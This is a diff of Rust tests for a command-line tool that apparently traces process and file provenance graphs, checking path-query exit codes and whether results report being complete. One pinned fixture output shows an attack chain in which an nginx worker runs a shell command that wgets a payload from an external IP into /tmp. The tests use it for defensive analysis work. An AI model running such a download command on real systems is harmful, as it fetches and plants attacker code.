@@ -1,6 +1,6 @@
 mod common;
 use aetia_cli::cli::BudgetArgs;
-use aetia_cli::{run_closure_query, run_path_query, Format, QueryKind};
+use aetia_cli::{run_closure_query, run_path_query, ExitCode, Format, QueryKind};
 use common::snapshot;
 
 fn no_budgets() -> BudgetArgs {
@@ -175,6 +175,7 @@ fn path_renders_the_route_between_two_selectors() {
         "/tmp/vUgefal",
         "0",
         Format::Text,
+        false,
     )
     .unwrap();
     assert!(out.contains("hops: 3"), "{out}");
@@ -190,6 +191,7 @@ fn an_unreachable_path_says_so_and_is_not_an_error() {
         "pid:4721",
         "0",
         Format::Text,
+        false,
     )
     .unwrap();
     assert!(out.contains("no path"), "{out}");
@@ -501,7 +503,8 @@ fn path_picks_the_fewest_hops_across_every_resolved_pair() {
         push(b, 2_000, EdgeKind::Write, mid(), t());
         push(b, 3_000, EdgeKind::Write, a2(), t());
     });
-    let (out, _) = run_path_query(&snap, "pid:77", "/tmp/target", "0", Format::Text).unwrap();
+    let (out, _) =
+        run_path_query(&snap, "pid:77", "/tmp/target", "0", Format::Text, false).unwrap();
     assert!(out.contains("hops: 1"), "{out}");
     assert!(out.contains("resolved: node#3 -> node#2"), "{out}");
 }
@@ -517,6 +520,7 @@ fn path_over_a_recreated_path_echoes_the_endpoints_it_chose() {
             "/tmp/vUgefal",
             after,
             Format::Text,
+            false,
         )
         .unwrap()
         .0
@@ -541,6 +545,7 @@ fn path_text_reports_how_many_entities_each_selector_matched() {
         "/tmp/vUgefal",
         "0",
         Format::Text,
+        false,
     )
     .unwrap();
     assert!(out.contains("from: 1 match"), "{out}");
@@ -561,9 +566,293 @@ fn a_missing_route_still_reports_the_match_counts() {
         "pid:4991",
         "0",
         Format::Text,
+        false,
     )
     .unwrap();
     assert!(out.contains("no path"), "{out}");
     assert!(out.contains("from: 2 matches"), "{out}");
     assert!(out.contains("to: 1 match"), "{out}");
+}
+
+// ---- path completeness ---------------------------------------------------
+
+/// Write a prebuilt graph beside the shared fixtures. The `path_severed_*`
+/// fixtures are not in `aetia_fixtures::all()`, so `snapshot(name)` cannot
+/// reach them.
+fn write_fixture(name: &str, graph: aetia_graph::Graph) -> std::path::PathBuf {
+    let dir = std::env::temp_dir().join("aetia-cli-text-custom");
+    std::fs::create_dir_all(&dir).unwrap();
+    let path = dir.join(format!("{name}.aetia"));
+    graph.write_snapshot(&path).unwrap();
+    path
+}
+
+#[test]
+fn an_incomplete_path_exits_three_only_when_asked() {
+    let g = write_fixture(
+        "path-severed-frontier",
+        aetia_fixtures::path_severed_frontier(),
+    );
+
+    let (_, code) =
+        run_path_query(&g, "pid:100", "path:/tmp/island", "0", Format::Text, false).expect("query");
+    assert_eq!(code, ExitCode::Ok, "a negative is not an error");
+
+    let (_, code) =
+        run_path_query(&g, "pid:100", "path:/tmp/island", "0", Format::Text, true).expect("query");
+    assert_eq!(
+        code,
+        ExitCode::Incomplete,
+        "--fail-on-truncated and not complete"
+    );
+}
+
+#[test]
+fn a_complete_path_exits_zero_even_with_the_flag() {
+    let g = write_fixture("false-dependency", aetia_fixtures::false_dependency());
+    let (_, code) = run_path_query(
+        &g,
+        "path:/etc/shadow",
+        "path:/tmp/vUgefal",
+        "0",
+        Format::Text,
+        true,
+    )
+    .expect("query");
+    assert_eq!(code, ExitCode::Ok, "a proven absence is complete");
+}
+
+/// `path:/tmp/s` resolves to two File nodes; the lower-id one is severed
+/// outbound and reaches nothing, the higher-id one has a route. Pairs are
+/// searched in node-id order, so the incomplete pair comes FIRST and the
+/// complete, route-bearing pair LAST: the aggregate must stay incomplete.
+#[test]
+fn one_incomplete_pair_makes_the_aggregate_incomplete() {
+    use aetia_model::{Attribution, Severed};
+    let g = custom("path-two-pairs", |b| {
+        push(
+            b,
+            5_000,
+            EdgeKind::Read,
+            file_ref(1, "/tmp/s"),
+            proc_ref(2, 50),
+        );
+        push(
+            b,
+            1_000,
+            EdgeKind::Read,
+            file_ref(3, "/tmp/s"),
+            proc_ref(4, 9),
+        );
+        b.note_drop(
+            &[Attribution {
+                entity: EntityId(1),
+                severed: Severed::Outbound,
+            }],
+            "outbound edges of the first /tmp/s were dropped",
+        );
+    });
+    let (out, code) =
+        run_path_query(&g, "path:/tmp/s", "pid:9", "0", Format::Text, true).expect("query");
+    assert!(
+        out.contains("hops: 1"),
+        "the later pair found a route: {out}"
+    );
+    assert_eq!(code, ExitCode::Incomplete, "the earlier pair was severed");
+}
+
+/// The shallow-severance route must say so in text; the whole output is pinned
+/// below, this is the quick probe.
+#[test]
+fn an_incomplete_path_says_so_in_text() {
+    let g = write_fixture(
+        "path-severed-shallow",
+        aetia_fixtures::path_severed_shallow(),
+    );
+    let (out, _) =
+        run_path_query(&g, "pid:100", "pid:101", "0", Format::Text, false).expect("query");
+    assert!(out.contains("complete: false"), "{out}");
+}
+
+// ---- whole-text path output ----------------------------------------------
+//
+// Every assertion below compares the COMPLETE output, line by line, so line
+// order and inner spacing are pinned. A `contains` probe pins neither, which is
+// how a mis-rendered line once lived for a whole branch.
+
+fn path_text(name: &str, g: aetia_graph::Graph, from: &str, to: &str) -> String {
+    let p = write_fixture(name, g);
+    let (out, code) = run_path_query(&p, from, to, "0", Format::Text, false).expect("query");
+    assert_eq!(code, ExitCode::Ok);
+    out
+}
+
+fn lines(ls: &[&str]) -> String {
+    let mut s = ls.join("\n");
+    s.push('\n');
+    s
+}
+
+#[test]
+fn the_whole_incomplete_negative_is_pinned_byte_for_byte() {
+    let out = path_text(
+        "wt-negative-incomplete",
+        aetia_fixtures::path_severed_frontier(),
+        "pid:100",
+        "path:/tmp/island",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "no path from pid:100 to path:/tmp/island at or after 1970-01-01T00:00:00.000000000Z",
+            "from: 1 match   to: 1 match",
+            "complete: false   1 expanded node had outbound edges dropped at ingest, so this absence is unproven",
+            "  severed: File /tmp/mid (the onward edges of /tmp/mid were dropped)",
+        ]),
+        "the statement is one line: the sentence is not broken mid-way"
+    );
+}
+
+/// The flagship case: a proven absence. It AFFIRMS its completeness rather
+/// than leaving the reader to infer it from the absence of a warning, which is
+/// the inference this whole concept exists to abolish. An earlier shape printed
+/// nothing here and was byte-identical to a pre-branch binary's output; that
+/// was a choice this test pinned, never a requirement of the spec.
+#[test]
+fn the_whole_complete_negative_is_pinned_byte_for_byte() {
+    let out = path_text(
+        "wt-negative-complete",
+        aetia_fixtures::false_dependency(),
+        "path:/etc/shadow",
+        "path:/tmp/vUgefal",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "no path from path:/etc/shadow to path:/tmp/vUgefal at or after 1970-01-01T00:00:00.000000000Z",
+            "from: 1 match   to: 1 match",
+            "complete: true   no expanded node had outbound edges dropped at ingest, so this absence is proven",
+        ]),
+        "a proven absence says so, and never by saying nothing"
+    );
+}
+
+/// C2: the pair that returns the route is itself incomplete. This is the case
+/// the spec's section 2 cares most about on the positive side: a route found,
+/// with a shorter one possibly hidden.
+#[test]
+fn the_whole_incomplete_route_is_pinned_byte_for_byte() {
+    let out = path_text(
+        "wt-route-incomplete",
+        aetia_fixtures::path_severed_shallow(),
+        "pid:100",
+        "pid:101",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "path   hops: 2   from 1970-01-01T00:00:00.000001000Z to 1970-01-01T00:00:00.000002000Z",
+            "after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match",
+            "resolved: node#0 -> node#2",
+            "complete: false   1 expanded node had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show",
+            "  severed: Process 100 start (an outbound edge of the start process was dropped)",
+            "",
+            "Process 100 start",
+            "+- Write  00:00:00.000  rec#1",
+            "   File /tmp/mid",
+            "   +- Read  00:00:00.000  rec#2",
+            "      Process 101 end",
+        ])
+    );
+}
+
+#[test]
+fn the_whole_complete_route_is_pinned_byte_for_byte() {
+    let out = path_text(
+        "wt-route-complete",
+        aetia_fixtures::wget_drop(),
+        "pid:4721",
+        "path:/tmp/vUgefal",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "path   hops: 3   from 1970-01-01T00:00:00.000002000Z to 1970-01-01T00:00:00.000004000Z",
+            "after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match",
+            "resolved: node#1 -> node#4",
+            "complete: true   no expanded node had outbound edges dropped at ingest, so no shorter route is hidden",
+            "",
+            "Process 4721 nginx: worker process",
+            "+- Spawn  00:00:00.000  rec#18419006",
+            "   Process 4988 /bin/sh -c wget http://81.49.200.166/vUgefal",
+            "   +- Spawn  00:00:00.000  rec#18419112",
+            "      Process 4991 wget http://81.49.200.166/vUgefal",
+            "      +- Write  00:00:00.000  rec#18429372",
+            "         File /tmp/vUgefal",
+        ])
+    );
+}
+
+/// The count phrase is the one piece of grammar in the block: `1 node had`,
+/// `2 nodes had`. Both severed nodes are listed, in ascending node-id order.
+#[test]
+fn two_severed_nodes_are_counted_in_the_plural_and_listed_in_order() {
+    let out = path_text(
+        "wt-plural",
+        aetia_fixtures::path_severed_ordered(),
+        "pid:100",
+        "pid:101",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "path   hops: 2   from 1970-01-01T00:00:00.000001000Z to 1970-01-01T00:00:00.000003000Z",
+            "after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match",
+            "resolved: node#2 -> node#3",
+            "complete: false   2 expanded nodes had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show",
+            "  severed: Process 102 mid (the outbound edges of both start and mid were dropped)",
+            "  severed: Process 100 start (the outbound edges of both start and mid were dropped)",
+            "",
+            "Process 100 start",
+            "+- Spawn  00:00:00.000  rec#2",
+            "   Process 102 mid",
+            "   +- Spawn  00:00:00.000  rec#3",
+            "      Process 101 end",
+        ])
+    );
+}
+
+/// Each severed node carries ITS OWN drop reason, not the first severed node's
+/// reason repeated. Nothing else in the suite could tell those apart: every
+/// other fixture severs one node, or severs two through a single `note_drop`
+/// so both read the same string. Appendix A tells an operator to read that
+/// reason to tell an expected gap from real damage, so a broadcast reason
+/// sends the investigation at the wrong telemetry record and the output still
+/// looks right.
+#[test]
+fn each_severed_node_reports_its_own_drop_reason_in_text() {
+    let out = path_text(
+        "wt-two-reasons",
+        aetia_fixtures::path_severed_two_reasons(),
+        "pid:100",
+        "pid:101",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "path   hops: 2   from 1970-01-01T00:00:00.000001000Z to 1970-01-01T00:00:00.000002000Z",
+            "after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match",
+            "resolved: node#0 -> node#2",
+            "complete: false   2 expanded nodes had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show",
+            "  severed: Process 100 start (an exec by the start process was never recorded)",
+            "  severed: Process 102 mid (a write by the mid process named a file no record defines)",
+            "",
+            "Process 100 start",
+            "+- Spawn  00:00:00.000  rec#1",
+            "   Process 102 mid",
+            "   +- Spawn  00:00:00.000  rec#2",
+            "      Process 101 end",
+        ]),
+        "two reasons, each beside the node it belongs to"
+    );
 }
